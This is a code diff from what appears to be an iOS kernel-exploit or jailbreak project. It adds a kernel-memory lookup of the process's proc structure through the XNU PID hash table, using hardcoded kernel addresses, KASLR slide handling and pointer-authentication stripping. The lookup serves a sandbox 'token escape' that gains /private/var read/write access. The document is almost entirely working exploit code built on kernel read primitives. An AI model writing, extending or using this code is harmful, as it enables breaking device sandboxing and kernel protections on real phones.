@@ -22,11 +22,18 @@
 #import "../kexploit/offsets.h"
 #import "../kexploit/xpaci.h"
 #import "../kexploit/terminus_backend.h"
+#import "../kexploit/terminus_duo_selftest.h"
 #import "../research/sandbox_research.h"
 #import "../kexploit/kexploit_opa334.h"
 
 // Terminus krw_api.m: exact zero store through the sealed zero carrier.
 extern int krw_kzero64(uint64_t kaddr);
+// Terminus krw_api.m: bulk read session + readiness (used by mtefix21 so the
+// sandbox walk runs on the fast bulk route instead of the sealed relay).
+extern int krw_kread_bulk_session_begin(void);
+extern int krw_kread_bulk_session_end(void);
+extern BOOL krw_is_ready(void);
+extern NSString *krw_last_error(void);
 
 // ---------------------------------------------------------------------------
 // mtefix19: safe /private/var read/write unlock for the iOS 27 Terminus target
@@ -127,6 +134,71 @@ static bool sbx_find_extension(uint64_t set, const char *path, uint64_t *extOut)
     return false;
 }
 
+static bool sbx_read_raw(uint64_t addr, void *out, size_t size) {
+    if (!out || size == 0 || !sbx_is_kernel_ptr(addr)) return false;
+    return terminus_backend_read(addr, out, size) == 0;
+}
+
+// mtefix21: XNU proc_pidhash lookup for this process -- the route Duo's
+// RCResolveProcByPID and lara's lara_krw_proc_by_pid use: descriptor ->
+// table -> bucket -> link -> proc, a handful of kernel reads instead of
+// walking allproc. Only enabled for the exact iPhone18,2 / 24A446 profile
+// whose descriptor VA is verified (Terminus offsets_24a94425.h, lara
+// libkrw.m build table); every other target returns false and the caller
+// falls back to proc_self().
+static uint32_t sbx_pid_hash(uint32_t pid) {
+    pid ^= pid >> 16;
+    pid *= 0x7feb352dU;
+    pid ^= pid >> 15;
+    pid *= 0x846ca68bU;
+    pid ^= pid >> 16;
+    return pid;
+}
+
+static bool sbx_resolve_self_proc_pidhash(pid_t wanted, uint64_t *procOut) {
+    if (!procOut || wanted <= 0) return false;
+    const char *profile = terminus_backend_profile_name();
+    if (!profile ||
+        (strcmp(profile, "iphone18,2-24A446") != 0 &&
+         strcmp(profile, "iphone18,2-24A446-kaslr") != 0)) {
+        return false;
+    }
+    uint64_t slide = terminus_backend_kernel_slide();
+    if (!slide) return false;
+    uint64_t descriptor = 0;
+    if (!sbx_read_raw(0xfffffe000b853618ULL + slide, &descriptor,
+                      sizeof descriptor)) {
+        return false;
+    }
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    if (shift < 32 || shift > 63) return false;
+    uint64_t mask = UINT64_MAX >> shift;
+    if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0) return false;
+    uint64_t table = descriptor | 0x00ff000000000000ULL;
+    uint64_t index = (uint64_t)(sbx_pid_hash((uint32_t)wanted) & (uint32_t)mask);
+    if (!sbx_is_kernel_ptr(table) || index > mask) return false;
+    uint64_t rawLink = 0;
+    if (!sbx_read_raw(table + index * 8ULL, &rawLink, sizeof rawLink))
+        return false;
+    uint64_t previousLink = 0;
+    for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
+        uint64_t link = xpaci(rawLink);
+        if (!sbx_is_kernel_ptr(link) || link < 0xa0ULL || link == previousLink)
+            break;
+        previousLink = link;
+        uint64_t proc = link - 0xa0ULL;   // p_pidhashlink
+        uint32_t pid = 0;
+        if (!sbx_read_raw(proc + off_proc_p_pid, &pid, sizeof pid))
+            return false;
+        if (pid == (uint32_t)wanted) {
+            *procOut = proc;
+            return true;
+        }
+        if (!sbx_read_raw(link, &rawLink, sizeof rawLink)) return false;
+    }
+    return false;
+}
+
 static int sbx_escape_tokens_var_rw(void) {
     if (check_sandbox_var_rw() == 0) return 0;
 
@@ -158,11 +230,49 @@ static int sbx_escape_tokens_var_rw(void) {
         return -1;
     }
 
+    // mtefix21: the walk below runs on krw_kreadbuf, which only takes the
+    // fast bulk route while an ANE bulk read session is open; without one it
+    // falls to the sealed per-qword relay, which fails on H18 ("terminus read
+    // failed" -> proc_self failed). The app's outer session is closed at the
+    // Duo handover and the Duo worker's session is idle-closed whenever
+    // Cyanide leaves the foreground (reopened only by a Duo command or the
+    // Apply path). Reopen the worker's session when the Duo session is alive;
+    // otherwise open one just for this walk and close it afterwards (same
+    // pattern as FilzaJailed27 krw_sandbox_issue_tokens).
+    BOOL openedBulkHere = NO;
+    if (TerminusDuoGeneralSessionActive()) {
+        if (!TerminusDuoGeneralSessionIdleBulkOpen()) {
+            printf("[SANDBOX] token escape: Duo bulk read session reopen failed; refusing (fail closed)\n");
+            sandbox_extension_release(handle);
+            return -1;
+        }
+        printf("[SANDBOX] token escape: Duo bulk read session open\n");
+    } else if (krw_is_ready()) {
+        int bulkStatus = krw_kread_bulk_session_begin();
+        if (bulkStatus == 0) {
+            openedBulkHere = YES;
+            terminus_backend_bulk_marker_write();
+            printf("[SANDBOX] token escape: opened bulk read session\n");
+        } else {
+            printf("[SANDBOX] token escape: bulk read session begin status=%d (%s)\n",
+                   bulkStatus, krw_last_error().UTF8String ?: "unknown");
+        }
+    }
+    // mtefix21: the op-error latch is sticky and process-wide; start clean so
+    // a read failure below is attributable to this walk.
+    krw_op_error_clear();
+
     bool ok = false;
-    uint64_t proc = proc_self();
+    uint64_t proc = 0;
+    if (sbx_resolve_self_proc_pidhash(getpid(), &proc)) {
+        printf("[SANDBOX] token escape: self proc via PID hash=%#llx\n", proc);
+    } else {
+        printf("[SANDBOX] token escape: PID hash lookup unavailable; using proc_self()\n");
+        proc = proc_self();
+    }
     uint64_t ro = 0, backref = 0, cred = 0, label = 0, sandbox = 0, set = 0, ext = 0;
     if (!sbx_is_kernel_ptr(proc)) {
-        printf("[SANDBOX] token escape: proc_self failed\n");
+        printf("[SANDBOX] token escape: self proc lookup failed (proc=%#llx)\n", proc);
     } else if (!sbx_read_ptr(proc + off_proc_p_proc_ro, &ro) ||
                !sbx_read_ptr(ro, &backref) ||
                (backref | 0x0f00000000000000ULL) != (proc | 0x0f00000000000000ULL)) {
@@ -204,6 +314,11 @@ static int sbx_escape_tokens_var_rw(void) {
     int released = sandbox_extension_release(handle);
     printf("[SANDBOX] token escape %s (temp handle released=%d)\n",
            ok ? "ok" : "failed", released == 0);
+    if (openedBulkHere) {
+        int bulkEnd = krw_kread_bulk_session_end();
+        if (bulkEnd == 0) terminus_backend_bulk_marker_clear();
+        printf("[SANDBOX] token escape: closed bulk read session (status=%d)\n", bulkEnd);
+    }
     return ok ? 0 : -1;
 }
 
